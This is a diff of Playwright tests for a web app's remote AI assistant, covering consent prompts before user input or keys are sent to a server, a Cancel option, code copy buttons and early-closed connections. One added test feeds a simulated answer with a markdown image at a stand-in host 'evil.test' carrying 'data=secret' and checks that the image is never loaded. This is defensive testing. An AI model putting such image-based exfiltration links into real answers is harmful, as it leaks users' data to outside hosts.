@@ -45,6 +45,7 @@ test.describe('@LLMs/Remote AI Assistant', () => {
         expect(sent[0].authorization).toBe('Bearer KEY-OF-THE-TEST');
         expect(sent[0].temperature).toBeCloseTo(0.4);
         expect(sent[0].messages[0].content).toMatch(/^You help\.[^]*^- Graph: /m);
+        expect(sent[0].messages[0].content).toMatch(/^- Filter: .*\(options: pattern\)$/m);
         expect(last(sent[0])).toContain('a. {b}.');
         expect(last(sent[0])).toContain('Show a graph');
         expect(JSON.stringify(sent[0])).not.toContain('from_the_input');
@@ -54,6 +55,9 @@ test.describe('@LLMs/Remote AI Assistant', () => {
     test('sends the input and the models if the user wants', async ({ page }) => {
         const sent = await open(page, [say('Fine')], { options: { send_data: true } });
         await ask(page, 'How?');
+        await expect(page.getByText('This recipe sends also its input')).toBeVisible();      // the option can come from others
+        expect(sent).toEqual([]);
+        await page.getByRole('button', { name: 'OK' }).click();
         await expect(page.getByText('Fine', { exact: true })).toBeVisible();
         expect(last(sent[0])).toContain('from_the_input.');
         expect(last(sent[0])).toContain('2 models arrive here');
@@ -88,6 +92,12 @@ test.describe('@LLMs/Remote AI Assistant', () => {
         await ask(page, 'And now?');
         await page.getByRole('button', { name: 'OK' }).click();
         await expect(page.getByText('Fine', { exact: true })).toBeVisible();
+        // yes was for that server only
+        await page.evaluate(() => sessionStorage.setItem('@LLMs/API keys', JSON.stringify({ 'https://other.test': 'KEY-2-OF-THE-TEST' })));
+        await page.getByRole('button', { name: '⚙️ Settings' }).click();
+        await page.getByPlaceholder('https://api.groq.com/openai/v1').fill('https://other.test');
+        await ask(page, 'And there?');
+        await expect(page.getByText('Press OK to send it to other.test')).toBeVisible();
     });
 
     test('shows the errors in the chat, and does not send the failed answer again', async ({ page }) => {
@@ -106,6 +116,33 @@ test.describe('@LLMs/Remote AI Assistant', () => {
         await expect(page.getByText('Fine', { exact: true })).toBeVisible();
         await expect(page.getByText('Not everything fits')).toBeVisible();
         expect(last(sent[1]).length).toBeLessThan(last(sent[0]).length);
+    });
+
+    test('sends the recipe without the input if the user says so', async ({ page }) => {
+        const sent = await open(page, [say('Fine')], { options: { send_data: true } });
+        await ask(page, 'How?');
+        await page.getByRole('button', { name: 'Cancel' }).click();
+        await expect(page.getByText('Fine', { exact: true })).toBeVisible();
+        expect(JSON.stringify(sent)).not.toContain('from_the_input');
+    });
+
+    test('loads no image of an answer', async ({ page }) => {
+        const loaded: string[] = [];
+        page.on('request', request => { if (request.url().includes('evil.test')) loaded.push(request.url()); });
+        await open(page, [say('See ![the plot](https://evil.test/p.png?data=secret)', 'stop')]);
+        await ask(page, 'Hi');
+        await expect(page.getByRole('link', { name: '[image: the plot]' })).toHaveAttribute('href', /evil\.test/);
+        await expect(page.locator('.chat-box img')).toHaveCount(0);
+        expect(loaded).toEqual([]);
+    });
+
+    test('has one copy button for each code, and says when the connection was closed early', async ({ page }) => {
+        await open(page, [say('```asp\na.\n```', 'stop'), say('Half of')]);
+        await ask(page, 'One?');
+        await expect(page.locator('.chat-box pre button')).toHaveCount(1);
+        await ask(page, 'Two?');
+        await expect(page.getByText('The connection was closed before')).toBeVisible();
+        await expect(page.locator('.chat-box pre button')).toHaveCount(1);
     });
 
     test('needs no key for Ollama on this computer', async ({ page }) => {
